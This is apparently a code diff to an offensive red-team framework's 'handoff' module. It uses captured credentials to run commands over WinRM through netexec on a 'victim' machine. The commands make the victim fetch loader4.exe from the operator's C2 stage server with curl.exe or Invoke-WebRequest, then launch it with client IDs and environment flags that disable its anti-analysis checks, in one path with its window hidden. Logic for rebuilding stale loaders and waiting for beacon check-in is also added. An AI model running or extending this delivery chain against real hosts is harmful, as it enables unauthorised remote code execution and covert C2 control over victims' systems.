@@ -912,8 +912,50 @@ def _password_file(password: str) -> Iterator[str]:
             pass
 
 
+def _winrm_run(
+    target: str,
+    user: str,
+    password: str,
+    command: str,
+    timeout: int,
+    flag: str,
+) -> tuple[bool, str]:
+    """Run one WinRM payload through netexec with the chosen shell flag.
+
+    Args:
+        target: Victim address.
+        user: Local or domain username.
+        password: Plaintext password (delivered to netexec through an
+            owner-only file; never in argv or logs).
+        command: Command line for the selected shell.
+        timeout: Subprocess timeout seconds.
+        flag: ``-x`` (cmd) or ``-X`` (PowerShell).
+
+    Returns:
+        ``(ok, output)`` — ok is True when netexec reports command
+        execution success.
+    """
+    binary = next((tool for tool in _WINRM_TOOLS if shutil.which(tool)), "")
+    if not binary:
+        return False, ""
+    try:
+        with _password_file(password) as password_path:
+            argv = [binary, "winrm", target, "-u", user, "-p", password_path, flag, command]
+            from core.safe_exec import safe_run_argv
+
+            completed = safe_run_argv(
+                argv,
+                timeout=timeout,
+                capture_output=True,
+            )
+    except Exception as exc:
+        return False, str(exc)
+    output = (completed.stdout or "") + (completed.stderr or "")
+    return completed.returncode == 0 and "Executed command" in output, output
+
+
 def _winrm_exec(target: str, user: str, password: str, command: str, timeout: int) -> tuple[bool, str]:
-    """Run one command over WinRM through netexec (no shell, no secrets logged).
+    """Run one command over WinRM through netexec (cmd shell).
 
     Args:
         target: Victim address.
@@ -927,23 +969,203 @@ def _winrm_exec(target: str, user: str, password: str, command: str, timeout: in
         ``(ok, output)`` — ok is True when netexec reports command
         execution success.
     """
-    binary = next((tool for tool in _WINRM_TOOLS if shutil.which(tool)), "")
-    if not binary:
-        return False, ""
-    try:
-        with _password_file(password) as password_path:
-            argv = [binary, "winrm", target, "-u", user, "-p", password_path, "-x", command]
-            from core.safe_exec import safe_run_argv
+    return _winrm_run(target, user, password, command, timeout, "-x")
 
-            completed = safe_run_argv(
-                argv,
-                timeout=timeout,
-                capture_output=True,
-            )
-    except Exception as exc:
-        return False, str(exc)
-    output = (completed.stdout or "") + (completed.stderr or "")
-    return completed.returncode == 0 and "Executed command" in output, output
+
+def _winrm_exec_ps(target: str, user: str, password: str, script: str, timeout: int) -> tuple[bool, str]:
+    """Run one PowerShell script over WinRM through netexec.
+
+    The loader is launched from PowerShell (``Start-Process`` with an
+    argument array); wrapping that in ``cmd /c powershell -c "..."`` loses
+    the inner quoting under netexec, so this variant passes the script
+    directly with ``-X``.
+
+    Args:
+        target: Victim address.
+        user: Local or domain username.
+        password: Plaintext password (delivered through an owner-only file).
+        script: PowerShell script text.
+        timeout: Subprocess timeout seconds.
+
+    Returns:
+        ``(ok, output)`` — ok is True when netexec reports success.
+    """
+    return _winrm_run(target, user, password, script, timeout, "-X")
+
+
+def _stage_host(payload: dict, target: str) -> str:
+    """Return the host the victim can actually reach for stage fetches.
+
+    ``c2_bind_address`` is the operator's chosen stage interface and wins
+    when set; otherwise a UDP route lookup yields the local interface on
+    the victim's network, then the payload ``lhost``. Keeping the bind
+    address first preserves the known-good fallback stage URL.
+
+    Args:
+        payload: Live payload mapping.
+        target: Victim address.
+
+    Returns:
+        The stage host, or an empty string when none resolves.
+    """
+    bind = str(payload.get("c2_bind_address", "") or "").strip()
+    if bind not in ("", "0.0.0.0", "::", "*"):
+        return bind
+    route = _reachable_source_ip(target).strip()
+    if route:
+        return route
+    return str(payload.get("lhost", "") or "").strip()
+
+
+def _anti_analysis_ps_prefix(payload: dict) -> str:
+    """Return a PowerShell env prefix for the loader anti-analysis knobs.
+
+    A lab build (``allow_vm_build``) skips every VM check at compile time,
+    but a stale or engagement loader still honours the runtime flags, so
+    the launch sets them explicitly. ``AA_SKIP_*`` is read either from the
+    user environment or ``HKCU\\Environment`` by the loader.
+
+    Args:
+        payload: Live payload mapping.
+
+    Returns:
+        A ``$env:NAME='1';`` prefix safe to prepend inside a PowerShell
+        ``-c`` command.
+    """
+    raw = payload.get("anti_analysis")
+    aa = raw if isinstance(raw, dict) else {}
+    lab = bool(aa.get("allow_vm_build"))
+    flags = {
+        "AA_SKIP_DEBUGGER": bool(aa.get("skip_debugger")) or lab,
+        "AA_SKIP_BIOS": bool(aa.get("skip_bios")) or lab,
+        "AA_SKIP_UPTIME": bool(aa.get("skip_uptime")) or lab,
+        "AA_SKIP_RAM": bool(aa.get("skip_ram")) or lab,
+    }
+    return " ".join(f"$env:{name}='{1 if on else 0}';" for name, on in flags.items())
+
+
+def _stage_listener_open(host: str, http_port: str) -> bool:
+    """Return True when a TCP listener answers on the stage HTTP port.
+
+    Args:
+        host: Stage host advertised to the victim.
+        http_port: Plain-HTTP stage port.
+
+    Returns:
+        True when either loopback or the stage host accepts a connection.
+    """
+    import socket
+
+    try:
+        port = int(http_port)
+    except (TypeError, ValueError):
+        return False
+    for candidate in ("127.0.0.1", host):
+        if not candidate:
+            continue
+        try:
+            with socket.create_connection((candidate, port), timeout=0.5):
+                return True
+        except OSError:
+            continue
+    return False
+
+
+def _ensure_stage_listener(payload: dict, tlog: Callable[[str], None]) -> bool:
+    """Ensure the plain-HTTP stage listener serving ``/s/`` is running.
+
+    The loader cannot speak TLS, so the handoff needs the HTTP listener
+    even when the HTTPS C2 is already up. A fast TCP probe skips the
+    headless start when the listener already answers.
+
+    Args:
+        payload: Live payload mapping.
+        tlog: Log callback.
+
+    Returns:
+        True when the listener is reachable after the check.
+    """
+    c2_port = str(payload.get("c2_port", 4444) or 4444)
+    http_port = str(payload.get("http_port", 8080) or 8080)
+    host = _stage_host(payload, "") or "127.0.0.1"
+    if _stage_listener_open(host, http_port):
+        return True
+    command = f"c2_server start --port {c2_port} --http-port {http_port}"
+    ok = _run_headless_fallback(command, 120, tlog)
+    if not ok:
+        tlog(f"[handoff] could not confirm the HTTP stage listener on port {http_port}")
+    return ok or _stage_listener_open(host, http_port)
+
+
+def _compressloader_root() -> Path:
+    """Return the CompressLoader build directory (overridable in tests).
+
+    Returns:
+        Path to the external CompressLoader tree.
+    """
+    return Path(__file__).resolve().parent.parent / "external/.exploit/CompressLoader"
+
+
+def _compressloader_stale(payload: dict, sessions_dir: Path | None = None) -> bool:
+    """Return True when the prebuilt loader4.exe must be rebuilt.
+
+    A loader older than ``loader4.c`` (no GS-free PEB resolver) or built
+    without the lab marker (``LZ_ALLOW_VM``) trips the anti-analysis gate
+    on a VirtualBox lab and is why the stage silently falls back. Both the
+    external build and the staged ``sessions/loader4.exe`` are checked.
+    Only a lab build (``allow_vm_build``) forces the rebuild so engagement
+    builds keep the operator's on-disk artefacts untouched.
+
+    Args:
+        payload: Live payload mapping.
+        sessions_dir: Sessions directory holding the staged loader.
+
+    Returns:
+        True when the chain must rebuild the loader.
+    """
+    raw = payload.get("anti_analysis")
+    aa = raw if isinstance(raw, dict) else {}
+    if not bool(aa.get("allow_vm_build")):
+        return False
+    root = _compressloader_root()
+    source = root / "loader4.c"
+    binaries = [root / "loader4.exe", (sessions_dir or Path("sessions")) / "loader4.exe"]
+    if not (root / "loader4.exe").is_file():
+        return False
+    for binary in binaries:
+        if not binary.is_file():
+            continue
+        try:
+            if source.is_file() and source.stat().st_mtime > binary.stat().st_mtime:
+                return True
+            blob = binary.read_bytes()
+        except OSError:
+            continue
+        if b"LZ_PEB_RDGSBASE" not in blob:
+            return True
+        if b"LZ_ALLOW_VM" not in blob:
+            return True
+        if b"LZ_LOADER_BREAKAWAY" not in blob:
+            return True
+    return False
+
+
+def _parse_loader_size(output: str) -> int:
+    """Return the staged loader size reported by a fetch command.
+
+    Args:
+        output: WinRM command output.
+
+    Returns:
+        The size in bytes, or 0 when the marker is absent.
+    """
+    for line in (output or "").splitlines():
+        if "LOADER:" in line:
+            try:
+                return int(line.rsplit("LOADER:", 1)[1].strip().split()[0])
+            except (IndexError, ValueError):
+                continue
+    return 0
 
 
 def _deploy_windows_loader_winrm(
@@ -976,13 +1198,9 @@ def _deploy_windows_loader_winrm(
     if not user or not password:
         tlog(f"[handoff] no working credentials for WinRM delivery to {target}; falling back to guidance")
         return False
-    # The stage URL must hit the address the C2 listeners actually BIND on
-    # (c2_bind_address); the payload lhost may point at a NIC the target
-    # never routes to, and the source IP is only a fallback.
-    bind_host = str(payload.get("c2_bind_address", "") or "").strip()
-    if bind_host in ("", "0.0.0.0", "::", "*"):
-        bind_host = _reachable_source_ip(target)
-    lhost = bind_host
+    # The stage URL must hit the interface that routes to the victim. Prefer
+    # the live route lookup over a stale c2_bind_address from another lab net.
+    lhost = _stage_host(payload, target)
     http_port = str(payload.get("http_port", 8080) or 8080)
     if not lhost:
         tlog("[handoff] cannot resolve a source address that routes to the target")
@@ -993,25 +1211,27 @@ def _deploy_windows_loader_winrm(
     # URL (403 on /s/loader4.exe)). A flat single fetch plus an explicit
     # size report decides the outcome; both C2 listeners serve /s/.
     fetch = (
-        "cmd /c curl.exe -s --max-time 20 -o loader4.exe "
+        "cmd /c curl.exe -s --max-time 20 -o \"%TEMP%\\loader4.exe\" "
         f"http://{lhost}:{http_port}/s/loader4.exe"
-        " & for %F in (loader4.exe) do @echo LOADER:%~zF"
+        " & for %F in (\"%TEMP%\\loader4.exe\") do @echo LOADER:%~zF"
     )
     # loader4 main() requires argc==4|5 with SEPARATE argv entries
     # (<Host> <Port> <Resource> [FluctuationMode]); a single comma string
     # would be one argument and the loader exits after printing usage.
     # The VM escape is compile-time (allow_vm_build); no runtime knob.
     client_id = client_id or _handoff_client_id(target)
-    fire = (
-        "cmd /c powershell -nop -c \"$env:LZ_CLIENT_ID='"
+    fire_ps = (
+        _anti_analysis_ps_prefix(payload)
+        + "$env:LZ_CLIENT_ID='"
         + client_id
-        + "'; Start-Process -FilePath "
-        "(Resolve-Path .\\loader4.exe).Path "
-        f"-ArgumentList '{lhost}','{http_port}','/s/payload.bin','2' -WindowStyle Hidden\""
+        + "'; $p = Join-Path $env:TEMP 'loader4.exe'; "
+        + f"Start-Process -FilePath $p -ArgumentList '{lhost}','{http_port}','/s/payload.bin','2' -NoNewWindow; "
+        + "Start-Sleep -Seconds 8"
     )
     staged_loader = sessions_dir / _LOADER_NAME
     staged_payload = sessions_dir / _STAGE_NAME
     force_build = _automated_beacon_needs_build(sessions_dir, payload)
+    force_build = _compressloader_stale(payload, sessions_dir) or force_build
     if force_build or not staged_loader.is_file() or not staged_payload.is_file():
         if force_build:
             tlog("[handoff] staged config is not the automated client id; rebuilding beacon")
@@ -1024,13 +1244,26 @@ def _deploy_windows_loader_winrm(
         return False
     tlog(f"[handoff] winrm delivery to {target} (user={user}, stage={lhost}:{http_port}, loader={expected_size}B)")
     ok, output = _winrm_exec(target, user, password, fetch, _WINRM_EXEC_TIMEOUT_S)
-    size = 0
-    for line in (output or "").splitlines():
-        if "LOADER:" in line:
-            try:
-                size = int(line.rsplit("LOADER:", 1)[1].strip())
-            except ValueError:
-                size = 0
+    size = _parse_loader_size(output)
+    if not ok or size < 1024:
+        # The HTTPS C2 may be up while the plain-HTTP stage listener is not.
+        # Bring it up, then retry the curl fetch once.
+        _ensure_stage_listener(payload, tlog)
+        ok, output = _winrm_exec(target, user, password, fetch, _WINRM_EXEC_TIMEOUT_S)
+        size = _parse_loader_size(output)
+    if not ok or size < 1024:
+        # curl.exe is inbox on Windows 10/Server 2019+, but some stripped
+        # images lack it. Fall back to a plain-HTTP Invoke-WebRequest (no
+        # TLS, so the PS 5.1 SChannel problem does not apply).
+        ps_fetch = (
+            "try { "
+            f"Invoke-WebRequest -UseBasicParsing -Uri 'http://{lhost}:{http_port}/s/loader4.exe' "
+            "-OutFile (Join-Path $env:TEMP 'loader4.exe') -TimeoutSec 20; "
+            "Write-Output ('LOADER:' + (Get-Item (Join-Path $env:TEMP 'loader4.exe')).Length) "
+            "} catch { Write-Output 'LOADER:0' }"
+        )
+        ok, output = _winrm_exec_ps(target, user, password, ps_fetch, _WINRM_EXEC_TIMEOUT_S)
+        size = _parse_loader_size(output)
     if not ok or size < 1024:
         tail = (output or "").strip()[-300:].replace("\n", " | ")
         tlog(f"[handoff] winrm fetch failed (size={size}): {tail or 'no output'}")
@@ -1041,7 +1274,7 @@ def _deploy_windows_loader_winrm(
             "the target fetched a 404/error page, not the loader"
         )
         return False
-    ok, output = _winrm_exec(target, user, password, fire, _WINRM_EXEC_TIMEOUT_S)
+    ok, output = _winrm_exec_ps(target, user, password, fire_ps, _WINRM_EXEC_TIMEOUT_S)
     if not ok:
         tail = (output or "").strip()[-300:].replace("\n", " | ")
         tlog(f"[handoff] loader launch failed: {tail or 'no output'}")
@@ -1062,6 +1295,8 @@ _CHAIN_PREP_STEPS: str = (
 )
 _CHAIN_PREP_DEADLINE_S: float = 1800.0
 _CHAIN_PREP_POLL_S: float = 15.0
+_CHAIN_PREP_MTIME_SKEW_S: float = 5.0
+_COMPRESSLOADER_CHECKIN_WAIT_S: float = 180.0
 _LOADER_NAME: str = "loader4.exe"
 _STAGE_NAME: str = "payload.bin"
 
@@ -1106,6 +1341,36 @@ def _automated_beacon_needs_build(sessions_dir: Path, payload: dict) -> bool:
     return str(data.get("username", "") or "").strip() != user or str(data.get("password", "") or "") != password
 
 
+def _chain_artifacts_fresh(loader: Path, stage: Path, since: float) -> bool:
+    """Return True when both chain artefacts exist and were (re)built since ``since``.
+
+    A forced chain prep must never report success from pre-existing
+    artefacts: a stale ``loader4.exe``/``payload.bin`` embeds the previous
+    C2 credentials and client id, so delivering it silently produces a
+    stage that never checks in while the real rebuild is still running.
+
+    Args:
+        loader: Staged loader path.
+        stage: Staged payload path.
+        since: Wall-clock timestamp (``time.time()``) captured before the
+            prep subprocess was spawned.
+
+    Returns:
+        True when both files exist with an mtime at or after ``since``
+        (minus a small filesystem-skew allowance).
+    """
+    threshold = since - _CHAIN_PREP_MTIME_SKEW_S
+    try:
+        return (
+            loader.is_file()
+            and stage.is_file()
+            and loader.stat().st_mtime >= threshold
+            and stage.stat().st_mtime >= threshold
+        )
+    except OSError:
+        return False
+
+
 def _run_chain_prep(
     host: str,
     sessions_dir: Path,
@@ -1125,7 +1390,8 @@ def _run_chain_prep(
         tlog: Log callback.
 
     Returns:
-        True when ``sessions/loader4.exe`` and ``sessions/payload.bin`` exist.
+        True when a fresh ``sessions/loader4.exe`` and ``sessions/payload.bin``
+        were staged by this prep run.
     """
     loader = Path("sessions") / _LOADER_NAME
     stage = Path("sessions") / _STAGE_NAME
@@ -1149,6 +1415,7 @@ def _run_chain_prep(
         env["NO_PROXY"] = "*"
         env["no_proxy"] = "*"
         env["LAZYOWN_AUTO_CRYPTO"] = "0"
+        started_at = time.time()
         with open(log_path, "ab", buffering=0) as log_file:
             subprocess.Popen(
                 worker_args,
@@ -1164,14 +1431,15 @@ def _run_chain_prep(
     deadline = time.time() + _CHAIN_PREP_DEADLINE_S
     while time.time() < deadline:
         time.sleep(_CHAIN_PREP_POLL_S)
-        if loader.exists() and stage.exists():
-            tlog("[handoff] chain prep complete: loader4.exe + payload.bin staged")
+        if _chain_artifacts_fresh(loader, stage, started_at):
+            tlog("[handoff] chain prep complete: fresh loader4.exe + payload.bin staged")
             return True
+    fresh = _chain_artifacts_fresh(loader, stage, started_at)
     tlog(
-        f"[handoff] chain prep deadline reached without both artefacts "
-        f"(loader={loader.exists()} stage={stage.exists()}); inspect {log_path.name}"
+        f"[handoff] chain prep deadline reached without fresh artefacts "
+        f"(loader={loader.exists()} stage={stage.exists()} fresh={fresh}); inspect {log_path.name}"
     )
-    return loader.exists() and stage.exists()
+    return fresh
 
 
 def _run_hyperloader_probe(target: str, tlog: Callable[[str], None]) -> None:
@@ -1252,16 +1520,18 @@ def _deploy_windows_loader(
             "TSVCPIPE virtual channel) once an interactive RDP foothold exists"
         )
         return False
-    lhost = str(payload.get("lhost", "") or "")
+    lhost = _stage_host(payload, target)
     http_port = str(payload.get("http_port", 8080) or 8080)
     if not lhost:
-        tlog("[handoff] payload lhost empty; cannot stage beacon delivery")
+        tlog("[handoff] cannot resolve a source address that routes to the target")
         return False
     force_build = _automated_beacon_needs_build(sessions_dir, payload)
+    force_build = _compressloader_stale(payload, sessions_dir) or force_build
     if force_build:
         tlog("[handoff] staged config is not the automated client id; rebuilding beacon")
     if not _run_chain_prep(target, sessions_dir, tlog, force=force_build):
         return False
+    _ensure_stage_listener(payload, tlog)
     client_id = client_id or _handoff_client_id(target)
     loader = sessions_dir / _LOADER_NAME
     tlog("[handoff] uploading loader over VirtIO-FS (guest agent runs as SYSTEM)")
@@ -1276,10 +1546,10 @@ def _deploy_windows_loader(
             "120",
             "powershell",
             "-c",
-            f"$env:LZ_CLIENT_ID='{client_id}'; Start-Process",
+            f"{_anti_analysis_ps_prefix(payload)}$env:LZ_CLIENT_ID='{client_id}'; Start-Process",
             "Z:\\loader4.exe",
             "-ArgumentList",
-            f"{lhost},{http_port},/s/payload.bin,2",
+            f"'{lhost}','{http_port}','/s/payload.bin','2'",
             "-WindowStyle",
             "Hidden",
         ],
@@ -1337,10 +1607,7 @@ def _run_headless_fallback(command: str, timeout_s: int, tlog: Callable[[str], N
 
 def _fallback_stage_endpoint(payload: dict, target: str) -> tuple[str, str]:
     """Return ``(host, http_port)`` for fallback stage URLs."""
-    host = str(payload.get("c2_bind_address", "") or "").strip()
-    if host in ("", "0.0.0.0", "::", "*"):
-        host = _reachable_source_ip(target)
-    return host, str(payload.get("http_port", 8080) or 8080)
+    return _stage_host(payload, target), str(payload.get("http_port", 8080) or 8080)
 
 
 def _deploy_windows_cve22077(
@@ -1500,7 +1767,12 @@ def _deliver_windows_beacon(
         if not launched:
             tlog(f"[handoff] {name} delivery did not launch")
             continue
-        stage_wait = wait_s if name == "beacon.exe" else min(wait_s, 90.0)
+        if name == "beacon.exe":
+            stage_wait = wait_s
+        elif name == "compressloader":
+            stage_wait = min(wait_s, _COMPRESSLOADER_CHECKIN_WAIT_S)
+        else:
+            stage_wait = min(wait_s, 90.0)
         live_id = _wait_for_beacon_client(target, sessions_dir, payload, stage_wait, tlog, client_id)
         if live_id:
             return live_id
